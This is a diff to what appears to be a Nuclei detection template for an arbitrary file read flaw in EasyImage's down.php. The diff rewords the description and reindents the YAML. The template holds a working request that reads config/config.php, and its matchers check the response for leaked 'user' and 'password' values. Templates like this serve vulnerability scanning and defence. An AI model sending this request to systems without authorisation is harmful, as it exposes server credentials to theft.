@@ -4,9 +4,9 @@ info:
   name: EasyImage down.php - Arbitrary File Read
   author: DhiyaneshDk
   severity: high
-  description: down.php file in EasyImage is vulnerable to arbitrary file read.
+  description: A vulnerability in the EasyImage software's 'down.php' file allows unauthorized access to sensitive files on the server. This could expose critical system information or data. The IT team should promptly update EasyImage or apply a security patch.
   reference:
-    - https://github.com/qingchenhh/qc_poc/blob/main/Goby/EasyImage_down.php_file_read.go
+  - https://github.com/qingchenhh/qc_poc/blob/main/Goby/EasyImage_down.php_file_read.go
   metadata:
     verified: true
     max-request: 1
@@ -14,26 +14,26 @@ info:
   tags: easyimage,lfi,exposure,config,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}/application/down.php?dw=config/config.php"
+- method: GET
+  path:
+  - "{{BaseURL}}/application/down.php?dw=config/config.php"
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "'user'=>"
-          - "'password'=>"
-          - "EasyImage"
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "'user'=>"
+    - "'password'=>"
+    - "EasyImage"
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - 'text/html'
+  - type: word
+    part: header
+    words:
+    - 'text/html'
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502201a577495110cf318319453881479a2ba574f16bd77f90561c1f419065df3e8e102210088235f54def9959450fe06db133ffa541d33a7a3cb24f34f69781feb496cfb82:922c64590222798bb761d5b6d8e72950
